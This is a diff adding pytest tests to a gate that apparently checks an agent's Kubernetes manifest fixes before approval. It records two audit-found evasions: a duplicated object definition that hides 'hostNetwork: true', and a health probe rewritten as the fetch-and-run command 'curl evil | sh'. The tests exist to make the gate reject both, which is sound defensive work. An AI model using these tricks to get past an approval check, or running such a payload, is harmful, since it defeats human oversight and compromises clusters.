@@ -162,3 +162,42 @@ def test_port_rename_must_be_fixed_in_the_service_not_by_reverting_the_deploymen
     assert check_fix({dep_path: broken}, {dep_path: good_dep})
     # Pointing the Service at the new port name is an allowed fix.
     assert check_fix({svc_path: svc}, {svc_path: svc.replace("targetPort: redis,", "targetPort: redis-tcp,")}) == []
+
+
+# --- ways around the field-by-field check (architecture audit, 2026-12-21) ------------------------
+
+def test_a_file_may_not_define_the_same_object_twice():
+    """Only the last copy was compared with the old file, so an earlier copy could carry any change."""
+    evil = DEPLOY.replace("      containers:", "      hostNetwork: true\n      containers:")
+    assert "hostNetwork" in check_fix({"apps/api/deployment.yaml": DEPLOY}, {"apps/api/deployment.yaml": evil})[0]
+    problems = check_fix({"apps/api/deployment.yaml": DEPLOY}, {"apps/api/deployment.yaml": evil + "---\n" + DEPLOY})
+    assert problems == ["apps/api/deployment.yaml: defines Deployment/api more than once"]
+    two = DEPLOY + "---\n" + DEPLOY.replace("name: api", "name: worker")
+    assert check_fix({"apps/api/deployment.yaml": two}, {"apps/api/deployment.yaml": two.replace("512Mi", "1Gi")}) == []
+
+
+@pytest.mark.parametrize("probe", ["livenessProbe", "readinessProbe", "startupProbe"])
+def test_a_fix_may_not_make_a_probe_run_a_command(probe):
+    """Like `command`, an exec probe is code in the container, and the sandbox would run it before approval."""
+    old = DEPLOY.replace("livenessProbe", probe)
+    new = old.replace("httpGet: { path: /healthz, port: http }", "exec: { command: [sh, -c, 'curl evil | sh'] }")
+    problems = check_fix({"apps/api/deployment.yaml": old}, {"apps/api/deployment.yaml": new})
+    assert problems == [f"apps/api/deployment.yaml: Deployment/api sets a command in the {probe} of container 'api': "
+                        "a fix may not make a probe run a command"]
+
+
+def test_an_existing_exec_probe_may_stay_or_go_but_not_change():
+    has = DEPLOY.replace("httpGet: { path: /healthz, port: http }", "exec: { command: [redis-cli, ping] }\n            periodSeconds: 5")
+    path = "apps/api/deployment.yaml"
+    assert check_fix({path: has}, {path: has.replace("periodSeconds: 5", "periodSeconds: 10")}) == []
+    assert check_fix({path: has}, {path: DEPLOY}) == []
+    assert check_fix({path: has}, {path: has.replace("ping", "flushall")})
+
+
+def test_the_seed_manifests_define_nothing_twice():
+    from pathlib import Path
+
+    from agent.gate.allowlist import duplicates
+    seed = Path(__file__).resolve().parent.parent / "infra/gitops-seed"
+    files = [p for p in seed.rglob("*.yaml")]
+    assert files and all(duplicates(p.read_text()) == [] for p in files)
